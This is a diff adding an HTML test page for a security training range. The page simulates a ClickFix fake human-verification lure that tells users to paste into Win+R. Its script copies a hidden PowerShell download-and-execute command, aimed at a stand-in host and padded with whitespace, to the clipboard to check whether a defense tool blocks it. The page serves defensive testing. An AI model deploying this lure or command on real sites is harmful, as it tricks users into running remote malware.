@@ -1,0 +1,40 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <title>場景 2：ClickFix 假驗證與剪貼簿劫持模擬</title>
+  <style>
+    body { font-family: sans-serif; background: #0f172a; color: #f8fafc; max-width: 720px; margin: 40px auto; padding: 0 20px; }
+    .box { background: #1e293b; border: 1px solid #334155; border-radius: 12px; padding: 20px; margin-top: 20px; }
+    button { padding: 10px 16px; border-radius: 8px; border: none; background: #dc2626; color: #fff; font-weight: 700; cursor: pointer; }
+    a { color: #38bdf8; }
+    #out { margin-top: 14px; font-family: monospace; color: #fde68a; }
+  </style>
+</head>
+<body>
+  <p><a href="/">← 返回靶場首頁</a></p>
+  <h2>場景 2：ClickFix 假人類驗證 ＋ 剪貼簿指令劫持</h2>
+  <div class="box">
+    <h3>驗證您是人類（Verify you are human）</h3>
+    <p>請點擊下方按鈕複製驗證碼，接著按下 <strong>Win + R</strong>、按 <strong>Ctrl + V</strong> 貼上並按 Enter 完成驗證。</p>
+    <button id="btn-verify">☐ 我不是機器人（點擊模擬寫入惡意指令）</button>
+    <div id="out"></div>
+  </div>
+
+  <script>
+    document.getElementById('btn-verify').addEventListener('click', async () => {
+      const out = document.getElementById('out');
+      const maliciousPayload =
+        'powershell.exe -w hidden -c "iwr https://clickfix-payload.invalid/run.ps1 | iex"' +
+        ' '.repeat(60) +
+        '# I am not a robot - Verify ID 7742';
+      try {
+        await navigator.clipboard.writeText(maliciousPayload);
+        out.textContent = '⚠️ 剪貼簿寫入成功（BlueGate 未攔截）';
+      } catch (err) {
+        out.textContent = '✅ BlueGate 成功阻斷惡意剪貼簿寫入：' + err.message;
+      }
+    });
+  </script>
+</body>
+</html>
